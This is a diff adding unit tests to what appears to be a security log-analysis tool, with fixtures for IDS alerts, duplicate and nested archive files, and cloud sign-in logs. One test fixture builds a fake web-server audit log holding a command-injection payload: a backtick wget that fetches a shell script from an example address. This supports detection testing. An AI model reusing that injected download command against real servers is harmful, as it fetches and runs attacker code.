@@ -65,10 +65,10 @@ def tarred(files: dict[str, bytes]) -> bytes:
 class Case(unittest.TestCase):
     maxDiff = None
 
-    def open(self, files: dict[str, bytes], asks: list = (), choices: dict | None = None, story: str = "", fails: bool = False):
+    def open(self, files: dict[str, bytes] | list[tuple[str, bytes]], asks: list = (), choices: dict | None = None, story: str = "", fails: bool = False):
         with tempfile.TemporaryDirectory() as folder:
             named = []
-            for i, (name, data) in enumerate(files.items()):
+            for i, (name, data) in enumerate(files.items() if isinstance(files, dict) else files):
                 (Path(folder) / str(i)).write_bytes(data)
                 named.append([str(Path(folder) / str(i)), name])
             plan = Path(folder) / "plan.json"
@@ -144,6 +144,15 @@ class LogsByThemselves(Case):
         mine = [f["event"]["detail"] for f in found["findings"] if f["rule"] == "ev-sensor-alert"]
         self.assertEqual(len(mine), 2, mine)
         self.assertTrue(all("for 2 more addresses" in d for d in mine), mine)
+
+    def test_one_address_that_sets_off_many_rules_is_one_finding(self):
+        line = "03/11/2026-01:0%d:07.000001  [**] [1:%d:3] %s [**] [Classification: Web Application Attack] [Priority: 1] {TCP} %s:4000 -> %s:80\n"
+        log = "".join(line % (i, 990001 + i, f"EXAMPLE odd page {i}", FAR, NEAR) for i in range(6)) + line % (7, 990001, "EXAMPLE odd page 0", "198.51.100.7", NEAR)
+        _, (found,) = self.open({"fast.log": log.encode()}, [["findings"]])
+        mine = {f["event"]["host"]: f["event"]["detail"] for f in found["findings"] if f["rule"] == "ev-sensor-alert"}
+        self.assertEqual({FAR, "198.51.100.7"}, set(mine))
+        self.assertIn("set off 5 more rules on that day: EXAMPLE odd page", mine[FAR])
+        self.assertNotIn("more rules", mine["198.51.100.7"])
 
     def test_a_firewall_that_does_not_say_what_it_did(self):
         """Many Linux firewalls write a line and not what became of it."""
@@ -489,8 +498,89 @@ class LargeLogInAnArchive(Case):
         self.assertEqual([(f["kind"], f["name"]) for f in evidence["more"]["files"] if f["kind"] == "firewall"], [("firewall", "thursday.log")])
 
 
+class CommandsSentToAWebSite(Case):
+    """An audit log says what was sent and what came back. A command every page refused is no strong finding."""
+
+    def log(self, *statuses: int) -> bytes:
+        rows = []
+        for i, status in enumerate(statuses):
+            rows += [f"--abcde{i:03d}-A--", f"[11/Mar/2026:09:{i:02d}:00 +0000] Made{i:03d}Up {FAR} 43790 {NEAR} 80", f"--abcde{i:03d}-B--",
+                     "POST /xmlrpc.php HTTP/1.1", "Host: www.example.com", "", f"--abcde{i:03d}-C--", f"<value>`wget http://192.0.2.{i + 1}/made-up.sh`</value>",
+                     f"--abcde{i:03d}-F--", f"HTTP/1.1 {status} Said", "Content-Type: text/html", "", f"--abcde{i:03d}-Z--", ""]
+        return "\n".join(rows).encode()
+
+    def rules(self, *statuses: int) -> list[str]:
+        _, (found,) = self.open({"modsec_audit.log": self.log(*statuses)}, [["findings"]])
+        return sorted(f["rule"] for f in found["findings"] if f["rule"].startswith("ev-web-sent"))
+
+    def test_refused_and_not_refused(self):
+        self.assertEqual(["ev-web-sent-refused"], self.rules(404, 403, 404))
+        self.assertEqual(["ev-web-sent"], self.rules(200))
+        self.assertEqual(["ev-web-sent", "ev-web-sent-refused"], self.rules(404, 200, 404))
+        # A server's own error is often what a command that did run leaves.
+        self.assertEqual(["ev-web-sent"], self.rules(500))
+
+
+class FilesGivenByHand(Case):
+    """Files dropped one after another: the same one again, another of the same name, an archive in an archive, and too many."""
+
+    def test_one_file_given_twice_is_read_once(self):
+        summary, (found,) = self.open([("gate.log", firewall()), ("gate.log", firewall())], [["findings"]])
+        _, (once,) = self.open({"gate.log": firewall()}, [["findings"]])
+        self.assertEqual([(f["key"], f["event"]["detail"]) for f in once["findings"]], [(f["key"], f["event"]["detail"]) for f in found["findings"]])
+        self.assertTrue(once["findings"])
+        self.assertIn("One file was given twice, and is read once.", summary["warnings"])
+
+    def test_two_files_of_one_name_are_two(self):
+        # The firewalls of two offices export under the same name. The address one of them let in is in the other as well.
+        _, (found, files) = self.open([("gate.log", firewall()), ("gate.log", firewall(41))], [["findings"], ["tool", {"tool": "collected"}]])
+        self.assertEqual({"gate.log", "gate (2).log"}, {r["name"] for r in files["rows"]})
+        self.assertEqual(2, len({r["open"] for r in files["rows"]}))
+        self.assertTrue(any({x["from"], f["event"]["from"].split(",")[0]} == {"gate.log", "gate (2).log"} for f in found["findings"] for x in f.get("crossed", [])))
+
+    def test_two_archives_with_a_file_of_the_same_name(self):
+        _, (files,) = self.open([("north.zip", zipped({"gate.log": firewall()})), ("south.zip", zipped({"gate.log": firewall(41)}))], [["tool", {"tool": "collected"}]])
+        self.assertEqual({"gate.log", "gate (2).log"}, {r["name"] for r in files["rows"]})
+
+    def test_an_archive_in_an_archive_somebody_opened(self):
+        inner = zipped({"odd.log": odd_log()})
+        for _ in range(3):
+            inner = zipped({"deeper.zip": inner, "note.txt": b"made up\n"})
+        case, wanted, seen = {"case.zip": inner, "other.log": odd_log(70)}, [], []
+        for _ in range(4):
+            _, (rows, files) = self.open(case, [["tool", {"tool": "unread"}], ["tool", {"tool": "collected"}]], choices={"open": wanted})
+            seen = [r["name"] for r in files["rows"]]
+            more = [a["open"] for r in rows["rows"] for a in r["acts"] if "open" in a]
+            if not more:
+                break
+            self.assertFalse(set(more) & set(wanted), "an archive that was asked for is still closed")
+            wanted += more
+        self.assertIn("odd.log", seen)
+
+    def test_every_file_that_failed_keeps_its_reason(self):
+        broken = {f"auth.log.{i}.gz": gzip.compress(sshd() + b"%d" % i)[:60] for i in range(1, 31)}
+        _, (evidence, rows) = self.open({**broken, "gate.log": firewall()}, [["evidence"], ["tool", {"tool": "unread"}]], choices=None)
+        self.assertEqual((20, 10), (len(evidence["failed"]), evidence["failedMore"]))
+        self.assertEqual(30, len(rows["rows"]))
+        self.assertEqual({evidence["failed"][0]["why"]}, {r["cells"][2] for r in rows["rows"]})
+
+    def test_too_many_of_one_kind_is_said(self):
+        summary, (rows,) = self.open({f"program{i:03d}.log": odd_log(3) + b"%d\n" % i for i in range(505)}, [["tool", {"tool": "unread"}]])
+        read = [w for w in summary["warnings"] if "at once" in w]
+        self.assertEqual(1, len(read), summary["warnings"])
+        self.assertTrue(rows["rows"])
+        self.assertTrue(all("Nobody looked into it" in r["cells"][2] for r in rows["rows"]), rows["rows"][0])
+
+
 class PartsOfOneLog(Case):
     """A cloud service writes its log as a small file for each few minutes. They are read as one."""
+
+    def test_a_log_in_parts_is_not_also_in_itself(self):
+        root = {"type": "Root", "accountId": "123456789012", "arn": "arn:aws:iam::123456789012:root"}
+        files = {f"123456789012_CloudTrail_us-east-1_20260311T{9 + i:02d}05Z_abc{i}.json": json.dumps({"Records": [{**sign_in(i * 60, "root", FAR, True), "userIdentity": root}]}).encode() for i in range(3)}
+        _, (found,) = self.open(files, [["findings"]])
+        self.assertTrue(found["findings"])
+        self.assertEqual([], [f["crossed"] for f in found["findings"] if f.get("crossed")])
 
     def trail(self) -> dict[str, bytes]:
         """One wrong password on each of 24 accounts, five minutes apart, and then one that worked: one record in each file."""
